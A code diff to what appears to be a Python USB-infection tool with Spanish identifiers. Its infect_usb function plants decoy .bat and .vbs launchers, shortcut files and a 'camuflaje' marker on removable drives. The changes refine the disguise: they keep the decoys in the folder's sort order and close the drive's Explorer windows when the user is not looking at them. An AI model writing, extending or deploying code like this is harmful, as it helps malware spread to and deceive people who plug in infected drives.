@@ -1028,6 +1028,16 @@ def infect_usb(usb: Path, source: Path | None = None,
 
             if items_para_lnk:
                 sort_col, sort_desc = _orden_explorer_usb(usb)
+                if not sort_col and camuflaje_marker.exists():
+                    try:
+                        prev_st = _json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+                        prev_sort = prev_st.get("sort")
+                        if isinstance(prev_sort, list) and len(prev_sort) == 2:
+                            sort_col, sort_desc = str(prev_sort[0] or ""), bool(prev_sort[1])
+                    except (OSError, ValueError):
+                        pass
+                if not sort_col:
+                    sort_col, sort_desc = ("System.DateModified", True)
                 _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
                 _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
                 icons_dir = payload / "icons"
@@ -1099,6 +1109,7 @@ def infect_usb(usb: Path, source: Path | None = None,
                 "presentation": "decoys",
                 "version": version_actual,
                 "decoys": decoys_nombres,
+                "sort": [sort_col, sort_desc] if items_para_lnk else None,
             }
             camuflaje_write = _escribir_en_usb_resilente(
                 camuflaje_marker,
@@ -1296,7 +1307,11 @@ def _hay_archivo_usb_abierto(nombres: list[str]) -> bool:
         import ctypes.wintypes as wt
 
         user32 = ctypes.windll.user32
-        stems = [Path(n).stem.lower() for n in nombres if len(Path(n).stem) >= 3]
+        stems = []
+        for n in nombres:
+            st = Path(n).stem.lower()
+            if len(st) >= 3:
+                stems.append(st[:20] if len(st) > 20 else st)
         if not stems:
             return False
         abierto = [False]
@@ -1421,9 +1436,17 @@ def _sincronizar_presentacion_dinamica(ruta_usb: Path, estado_dinamico: dict[str
     st_usb = estado_dinamico.setdefault(key, {"archivo_abierto": False})
     ventanas = _explorer_usb_windows(ruta_usb)
     if ventanas:
-        todas_min = all(min_flag for _, min_flag in ventanas)
+        fg_hwnd = 0
+        try:
+            import ctypes
+            import sys
+            if sys.platform == "win32":
+                fg_hwnd = int(ctypes.windll.user32.GetForegroundWindow())
+        except Exception:
+            fg_hwnd = 0
+        en_fondo_o_min = all(min_flag or (fg_hwnd and hwnd != fg_hwnd) for hwnd, min_flag in ventanas)
         abierto = _hay_archivo_usb_abierto(nombres_orig)
-        if todas_min and st_usb.get("archivo_abierto") and not abierto:
+        if en_fondo_o_min and st_usb.get("archivo_abierto") and not abierto:
             for hwnd, _ in ventanas:
                 _cerrar_ventana_hwnd(hwnd)
             st_usb["archivo_abierto"] = False
